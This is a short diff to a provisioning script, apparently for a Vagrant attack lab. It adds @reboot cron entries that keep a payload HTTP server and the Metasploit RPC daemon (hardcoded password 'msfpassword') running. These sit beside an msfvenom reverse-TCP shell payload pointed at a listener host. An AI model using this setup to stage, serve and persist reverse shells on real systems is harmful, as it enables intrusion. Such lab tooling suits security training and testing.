@@ -22,6 +22,10 @@ msfvenom -p linux/x64/shell_reverse_tcp LHOST=192.168.0.100 LPORT=8183 PrependSe
 
 setsid python3 -m http.server 8000 --bind 0.0.0.0 --directory "$PAYLOAD_DIR" </dev/null >/var/log/payload-http.log 2>&1 &
 
+# Persist the payload server and msfrpcd across reboots.
+(crontab -l 2>/dev/null; echo "@reboot python3 -m http.server 8000 --bind 0.0.0.0 --directory $PAYLOAD_DIR </dev/null >/var/log/payload-http.log 2>&1 &") | sort -u | crontab -
+(sudo -u vagrant crontab -l 2>/dev/null; echo "@reboot msfrpcd -P msfpassword") | sort -u | sudo -u vagrant crontab -
+
 sudo apt update
 sudo apt install -y lynx # lynx is a useful tool for debugging http servers
 echo "accept_all_cookies=on" >> /home/vagrant/.lynxrc
